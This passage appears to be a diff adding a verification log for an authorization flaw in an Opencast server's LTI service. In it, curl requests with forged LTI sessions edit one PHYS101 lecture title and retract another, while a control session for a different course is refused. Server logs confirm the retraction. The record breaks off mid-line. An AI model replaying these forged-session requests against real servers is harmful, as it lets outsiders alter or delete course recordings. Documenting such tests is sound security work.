@@ -1,0 +1,60 @@
+# 2026-11-19T10:16:24Z write phase. PHYS101 ACL: COURSE-PHYS101_Instructor read+write.
+## State before, as admin
+   admin GET /api/events/d419446a-fec6-4644-a5b8-6c735d7d518c -> HTTP 200 title='PHYS101 Lecture 1 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+   admin GET /api/events/90256dee-c12d-4330-8d6e-549e1b61768c -> HTTP 200 title='PHYS101 Lecture 2 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+
+## F. Control: forged session for COURSE-CHEM200 (Instructor) tries to edit Lecture 1 and delete Lecture 2
+$ curl -b JSESSIONID=<forged CHEM200> -X POST $B/lti-service/d419446a-fec6-4644-a5b8-6c735d7d518c/metadata --data-urlencode metadataJson=[{"flavor":"dublincore/episode","fields":[{"id":"title","value":"DEFACED by CHEM200 session"}]}]
+   HTTP 404
+
+$ curl -b JSESSIONID=<forged CHEM200> -X DELETE $B/lti-service/90256dee-c12d-4330-8d6e-549e1b61768c
+   HTTP 500
+
+## State after the control, as admin
+   admin GET /api/events/d419446a-fec6-4644-a5b8-6c735d7d518c -> HTTP 200 title='PHYS101 Lecture 1 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+   admin GET /api/events/90256dee-c12d-4330-8d6e-549e1b61768c -> HTTP 200 title='PHYS101 Lecture 2 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+
+## G. Forged session for COURSE-PHYS101 (Instructor, unknown key, empty secret) edits Lecture 1
+$ curl -b JSESSIONID=<forged PHYS101> -X POST $B/lti-service/d419446a-fec6-4644-a5b8-6c735d7d518c/metadata --data-urlencode metadataJson=[{"flavor":"dublincore/episode","fields":[{"id":"title","value":"PHYS101 Lecture 1 - EDITED BY FORGED LTI SESSION"}]}]
+   HTTP 200
+
+
+## H. The same forged session deletes Lecture 2
+$ curl -b JSESSIONID=<forged PHYS101> -X DELETE $B/lti-service/90256dee-c12d-4330-8d6e-549e1b61768c
+   HTTP 204
+
+
+## State after, as admin (polling until Lecture 2 is gone, max ~3 min)
+   10:19:27
+   admin GET /api/events/d419446a-fec6-4644-a5b8-6c735d7d518c -> HTTP 200 title='PHYS101 Lecture 1 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+   admin GET /api/events/90256dee-c12d-4330-8d6e-549e1b61768c -> HTTP 200 title='PHYS101 Lecture 2 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED
+-- admin /search/episode.json?sid=PHYS101 (published engage index)
+   total=1 ['PHYS101 Lecture 1 (lab)']
+
+# 2026-11-19T10:21:26Z write phase, part 2
+# Note on G above: a minimal metadataJson (one field) returned HTTP 200 and took a new snapshot (log:
+# 'Creating new version 2 of media package d419446a-fec6-4644-a5b8-6c735d7d518c') but left the title unchanged. The LTI tools send the
+# whole array that GET /lti-service/<id>/metadata returns, so this part uses that format.
+# Admin first resets the title, so the before/after is visible:
+   admin PUT title reset -> HTTP 204
+   admin /api/events/<Lecture 1>/metadata title = ['PHYS101 Lecture 1 (lab)']
+
+## G2-control. Forged session for COURSE-CHEM200 (Instructor) tries the full-form edit of Lecture 1
+   GET /lti-service/<Lecture 1>/metadata -> HTTP 404
+   (GET body is not metadata JSON; posting the attacker's own full-form JSON copied from the PHYS101 session instead)
+   POST /lti-service/<Lecture 1>/metadata (full metadata array, title changed) -> HTTP 404
+   admin /api/events/<Lecture 1>/metadata title = ['PHYS101 Lecture 1 (lab)']
+
+## G2. Forged session for COURSE-PHYS101 (Instructor, unknown key, empty secret) does the full-form edit
+   GET /lti-service/<Lecture 1>/metadata -> HTTP 200
+   POST /lti-service/<Lecture 1>/metadata (full metadata array, title changed) -> HTTP 200
+   admin /api/events/<Lecture 1>/metadata title = ['PHYS101 Lecture 1 - EDITED BY FORGED LTI SESSION']
+
+## H2. What the delete in H did, as admin
+   admin /api/events/<Lecture 2>: title='PHYS101 Lecture 2 (lab)' status=EVENTS.EVENTS.STATUS.PROCESSED publications=[]
+   admin GET Lecture 2 published track -> HTTP 404
+   admin /search/episode.json?sid=PHYS101: total=1 ['PHYS101 Lecture 1 (lab)']
+   Opencast log at 10:16:44 (retract workflow created by lti:evil-guid:mallory):
+     2026-11-19T10:16:29,465 | INFO  | (RetractEngageWorkflowOperationHandler:187) - Retracting media package 90256dee-c12d-4330-8d6e-549e1b61768c from download/streaming distribution channel
+     2026-11-19T10:16:35,446 | INFO  | (SearchServiceIndex:435) - Marking media package 90256dee-c12d-4330-8d6e-549e1b61768c as deleted in search index
+     2026-11-19T10:16:44,613 | WARN  | (RetractionListener:77) - The retract workflow "Retract" (id: 844, created by: lti:evil-guid:mallory, media package 90256dee-c12d-4330-8d6e-549e1b61768c) has some non-retracted publications, refusing to orphan them. Remaining publications: [http://localhost:8080/editor-ui/index.html?id=9025
